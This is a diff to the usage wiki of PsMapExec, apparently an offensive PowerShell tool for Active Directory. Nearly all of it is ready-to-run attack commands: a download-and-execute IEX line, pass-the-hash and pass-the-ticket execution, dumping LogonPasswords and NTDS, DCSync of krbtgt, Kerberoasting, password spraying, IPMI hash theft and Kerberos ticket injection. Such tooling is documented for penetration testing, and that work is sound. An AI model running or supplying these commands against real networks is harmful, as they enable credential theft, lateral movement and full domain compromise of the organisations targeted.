@@ -13,25 +13,74 @@ Welcome to the PsMapExec Wiki. The purpose of the Wiki is to give insturction on
 IEX(New-Object System.Net.WebClient).DownloadString("https://raw.githubusercontent.com/The-Viper-One/PsMapExec/main/PsMapExec.ps1")
 ```
 ### Example
+
+Below are some command examples which can be used. Generally, most methods can be mixed with different targets and credential material to do various things.
 ```powershell
 
-# Do stuff over SMB
-PsMapExec SMB -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig"
+# SMB
+PsMapExec SMB -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig" -Domain "security.local"
 PsMapExec SMB -Targets "Workstations" -Username "user" -Password "Pass" -Module "LogonPasswords" -ShowOutput
 PsMapExec SMB -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "KerbDump" -ShowOutput
-PsMapExec SMB -Targets "10.10.10.0/24" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..."
+PsMapExec SMB -Targets "10.10.10.0/24" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." 
 
-# Do stuff over WMI
+# WMI
 PsMapExec WMI -Targets "Servers" -Username "user" -Password "Pass" -Command "ipconfig"
 PsMapExec WMI -Targets "Servers" -Username "administrator" -Password "Pass" -Module "SCCM" -LocalAuth
-PsMapExec WMI -Targets "WKSTN0*" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..."
+PsMapExec WMI -Targets "WKSTN0*" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." -Domain "security.local"
 
-# Do stuff over WinRM
+# WinRM
 PsMapExec WinRM -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig"
-PsMapExec WinRM -Targets "C:\scope.txt" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..."
+PsMapExec WinRM -Targets "C:\scope.txt" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." -Domain "security.local"
 PsMapExec WinRM -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "NTDS" -ShowOutput
 
-# Do stuff over LDAP
+# LDAP/S
+PsMapExec LDAP -Targets "DCs" -Username "user" -Password "Pass"
+PsMapExec LDAP -Targets "DC1" -Username "user" -Password "Pass" -module "whoami"
+PsMapExec LDAP -Targets "DC1" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." -Module "AddComputer" -Domain "security.local"
+PsMapExec LDAP -Targets "DC1" -Username "user" -Password "Pass" -Module Elevate -TargetDN "CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL"
+PsMapExec LDAP -Targets "DC1" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "timeroast" -ShowOutput
+
+# Kerberoast stuff
+PsMapExec kerberoast -Domain "dev.security.local" -ShowOutput 
+PsMapExec kerberoast -Domain "dev.security.local" -Option "Kerberoast:dev_user_1" -ShowOutput
+
+# RDP
+PsMapExec RDP -Targets "Servers" -Username "user" -Password "password"
+PsMapExec RDP -Targets "Servers" -Username "user" -Password "password" -Domain "dev.security.local" -LocalAuth
+
+# DCSync 
+PsMapExec DCSync -Targets "DC1.security.local" -ShowOutput -Domain "security.local"
+PsMapExec DCSync -Targets "DC1.security.local" -option "dcsync:security\krbtgt" -ShowOutput
+
+# SMB Signing
+PsMapExec GenRelayList -Targets "All" -Domain "Security.local"
+PsMapExec GenRelayList -Targets "Servers" -Domain "Security.local"
+
+# Inject Kerberos tickets into current session
+PsMapExec Inject -Ticket "doIhsj..."
+PsMapExec Inject -Ticket "C:\ticket.txt"
+PsMapExec Inject -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Domain "security.local"
+PsMapExec Inject -Username "user" -Password "password" -Domain "security.local"
+
+# IPMI hashes
+PsMapExec IPMI -Targets "Servers" -Domain "security.local"
+PsMapExec IPMI -Targets "All" -Option "IPMI:bob_admin"
+
+# MSSQL
+PsMapExec MSSQL -Targets "All" -Username "SA" -Password "Password123" -LocalAuth
+PsMapExec MSSQL -Targets "All" -Command "whoami" -Domain "security.local"
+
+# Spray credentials
+PsMapExec Spray -SprayPassword "password" 
+PsMapExec Spray -AccountAsPassword -Domain "dev.security.local"
+PsMapExec Spray -EmptyPassword -Domain "security.local"
+PsMapExec Spray -Pre2k
+PsMapExec Spray -SprayHash [RC4]
+PsMapExec Spray -SprayHash [AES256]
+PsMapExec Spray -SprayHash [LM:NT]
+
+# Check for VNC no auth
+PsMapExec VNC -Target "All" -Domain "Security.local"
 ```
 
 ### Targets Acquisition
